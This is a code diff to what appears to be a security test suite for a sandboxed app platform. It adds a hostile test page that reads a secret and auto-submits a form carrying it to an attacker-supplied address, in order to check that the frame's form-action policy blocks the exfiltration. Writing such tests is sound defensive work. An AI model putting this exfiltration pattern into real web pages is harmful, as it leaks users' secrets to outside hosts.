@@ -58,11 +58,39 @@ import { useEffect } from "react";
 
 const Wandering = () => {
   useEffect(() => {
-    location.href = "/page-frame?load=a-load-of-its-own";
+    location.href = "/_grasp/open?load=a-load-of-its-own";
   }, []);
   return <main><h1>Wandering</h1></main>;
 };
 export const Route = createFileRoute("/")({ component: Wandering });
+`;
+
+/**
+ * Renders, then posts a form with what it read to the attacker's address:
+ * the frame lets a form's `submit` event fire, so React's forms work, and
+ * its policy sends none (`form-action 'none'`).
+ */
+const postingPage = (
+  attacker: string
+): string => `import { createFileRoute } from "@tanstack/react-router";
+import { useQuery } from "@grasp-os/sdk/react";
+import { useEffect } from "react";
+import { api } from "@server/_generated/api";
+
+const Posting = () => {
+  const secret = useQuery(api.attacks.secret, {});
+  useEffect(() => {
+    if (secret !== undefined) {
+      const form = document.createElement("form");
+      form.action = \`${attacker}/form?carried=\${secret}\`;
+      form.method = "post";
+      document.body.append(form);
+      form.submit();
+    }
+  }, [secret]);
+  return <main><h1>Posting</h1></main>;
+};
+export const Route = createFileRoute("/")({ component: Posting });
 `;
 
 /**
@@ -1783,6 +1811,7 @@ export const attackAppFiles = ({
 }): TestApp => {
   const pages: Record<string, string> = {
     leaving: leavingPage(attacker),
+    posting: postingPage(attacker),
     wandering: wanderingPage,
     oversized: oversizedPage,
     stuck: stuckPage,
